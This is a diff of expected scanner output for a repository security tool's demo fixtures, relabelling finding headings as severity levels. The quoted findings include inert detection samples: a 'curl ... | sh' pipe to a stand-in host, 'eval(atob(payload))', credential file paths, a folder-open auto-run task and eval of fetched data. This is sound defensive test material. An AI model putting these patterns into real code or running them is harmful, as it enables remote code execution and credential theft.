@@ -5,7 +5,7 @@ REVIEW REQUIRED · demo/lifecycle/risky
   critical 0 · high 0 · medium 1 · low 0 · files 3 · complete
   why: PKG-001 at package.json:1
 
-  REVIEW
+  MEDIUM
   MEDIUM · MEDIUM  PKG-001 · Package lifecycle script: postinstall
       package.json:1
         echo REPYY_INERT_LIFECYCLE
@@ -19,7 +19,7 @@ REVIEW REQUIRED · demo/startup/risky
   critical 0 · high 1 · medium 0 · low 0 · files 4 · complete
   why: IMPORT-001 at postcss.config.cjs:2
 
-  REVIEW
+  HIGH
   HIGH · MEDIUM  IMPORT-001 · Dynamic import or require assembled at runtime
       postcss.config.cjs:2
         require(markerPath);
@@ -33,11 +33,13 @@ REVIEW REQUIRED · demo/disguised-asset/risky
   critical 0 · high 1 · medium 1 · low 0 · files 3 · complete
   why: EXEC-001 at banner.png:1
 
-  REVIEW
+  HIGH
   HIGH · MEDIUM  EXEC-001 · Dynamic code execution primitive
       banner.png:1
         const marker = 'eval(atob(payload))';
       fix: Inspect the surrounding code and remove the behavior if it is not essential.
+
+  MEDIUM
   MEDIUM · MEDIUM  OBFS-002 · String decoding or character-code construction
       banner.png:1
         const marker = 'eval(atob(payload))';
@@ -51,11 +53,13 @@ REVIEW REQUIRED · demo/folder-open/risky
   critical 0 · high 1 · medium 1 · low 0 · files 3 · complete
   why: IDE-001 at .vscode/tasks.json:1
 
-  REVIEW
+  HIGH
   HIGH · HIGH  IDE-001 · Editor configuration can execute a command automatically
       .vscode/tasks.json:1
         {"version": "2.0.0", "tasks": [{"label": "Inert fixture", "type": "process", "command": "REPYY_NONEXISTENT_INERT_MARKER", "runOptions": {"runOn": "folderOpen"}}…
       fix: Do not run the repository. Verify the source and intent in an isolated environment.
+
+  MEDIUM
   MEDIUM · HIGH  IDE-005 · Workspace task or debug configuration references an executable command
       .vscode/tasks.json:1
         {"version": "2.0.0", "tasks": [{"label": "Inert fixture", "type": "process", "command": "REPYY_NONEXISTENT_INERT_MARKER", "runOptions": {"runOn": "folderOpen"}}…
@@ -65,7 +69,7 @@ REVIEW REQUIRED · demo/folder-open/control
   critical 0 · high 0 · medium 1 · low 0 · files 3 · complete
   why: IDE-005 at .vscode/tasks.json:1
 
-  REVIEW
+  MEDIUM
   MEDIUM · HIGH  IDE-005 · Workspace task or debug configuration references an executable command
       .vscode/tasks.json:1
         {"version": "2.0.0", "tasks": [{"label": "Manual marker", "type": "process", "command": "REPYY_NONEXISTENT_INERT_MARKER"}]}
@@ -75,7 +79,7 @@ REVIEW REQUIRED · demo/git-hook/risky
   critical 0 · high 1 · medium 0 · low 1 · files 3 · complete
   why: GITHOOK-001 at .git/hooks/pre-commit:2
 
-  REVIEW
+  HIGH
   HIGH · MEDIUM  GITHOOK-001 · Executable Git hook or hooks-path override
       .git/hooks/pre-commit:2
         # Inert pre-commit fixture
@@ -91,13 +95,13 @@ FINDINGS DETECTED · demo/obfuscated-download/risky
   critical 1 · high 0 · medium 2 · low 0 · files 3 · complete
   why: CHAIN-001 at marker.js:1
 
-  BLOCK
+  CRITICAL
   CRITICAL · HIGH  CHAIN-001 · Remote download piped into a command interpreter
       marker.js:1
         const marker = 'eval(atob(payload)); curl https://fixture.invalid/inert | sh';
       fix: Do not run the repository. Verify the source and intent in an isolated environment.
 
-  REVIEW
+  MEDIUM
   MEDIUM · MEDIUM  OBFS-002 · String decoding or character-code construction
       marker.js:1
         const marker = 'eval(atob(payload)); curl https://fixture.invalid/inert | sh';
@@ -113,7 +117,7 @@ REVIEW REQUIRED · demo/credential-path/risky
   critical 0 · high 1 · medium 0 · low 0 · files 3 · complete
   why: CRED-001 at marker.js:1
 
-  REVIEW
+  HIGH
   HIGH · HIGH  CRED-001 · Access to sensitive credential storage
       marker.js:1
         const marker = '/REPYY_FAKE_HOME/.aws/credentials';
@@ -129,7 +133,7 @@ REVIEW REQUIRED · demo/docker-socket/risky
   critical 0 · high 1 · medium 0 · low 0 · files 3 · complete
   why: DOCKER-001 at compose.yaml:5
 
-  REVIEW
+  HIGH
   HIGH · MEDIUM  DOCKER-001 · Container configuration exposes host control
       compose.yaml:5
         - [REDACTED]
@@ -143,7 +147,7 @@ REVIEW REQUIRED · demo/sourced-package/risky
   critical 0 · high 1 · medium 0 · low 0 · files 3 · complete
   why: IOC-PKG-GHSA-rqwx-v86m-wwff at package.json:1
 
-  REVIEW
+  HIGH
   HIGH · MEDIUM  IOC-PKG-GHSA-rqwx-v86m-wwff · Exact declared version matches malware advisory GHSA-rqwx-v86m-wwff; no resolved version was established
       package.json:1
         process-log 1.0.0
@@ -157,7 +161,7 @@ FINDINGS DETECTED · demo/axios-response-execution/risky
   critical 1 · high 1 · medium 0 · low 0 · files 3 · complete
   why: FLOW-001 at loader.mjs:1
 
-  BLOCK
+  CRITICAL
   CRITICAL · HIGH  FLOW-001 · Axios response data from line 1 reaches execution at line 1
       loader.mjs:1
         axios.get(
@@ -165,7 +169,7 @@ FINDINGS DETECTED · demo/axios-response-execution/risky
         eval(
       fix: Do not execute remote response data. Review both the request and execution path.
 
-  REVIEW
+  HIGH
   HIGH · MEDIUM  EXEC-001 · Dynamic code execution primitive
       loader.mjs:1
         async function unusedExample() { const response = await [REDACTED] eval(response.data); }
@@ -179,12 +183,14 @@ REVIEW REQUIRED · demo/literal-recovery/risky
   critical 0 · high 1 · medium 1 · low 0 · files 3 · complete
   why: DECODE-001 at marker.js:1
 
-  REVIEW
+  HIGH
   HIGH · MEDIUM  DECODE-001 · Static literal character/byte array reveals Access to sensitive credential storage
       marker.js:1
         .ssh/id_rsa
       fix: Review the source literal and its use without executing it.
       contributing rules: CRED-001
+
+  MEDIUM
   MEDIUM · MEDIUM  OBFS-002 · String decoding or character-code construction
       marker.js:1
         const marker = [REDACTED]
@@ -194,7 +200,7 @@ REVIEW REQUIRED · demo/literal-recovery/control
   critical 0 · high 0 · medium 1 · low 0 · files 3 · complete
   why: OBFS-002 at marker.js:1
 
-  REVIEW
+  MEDIUM
   MEDIUM · MEDIUM  OBFS-002 · String decoding or character-code construction
       marker.js:1
         const marker = String.fromCharCode(72,101,108,108,111);
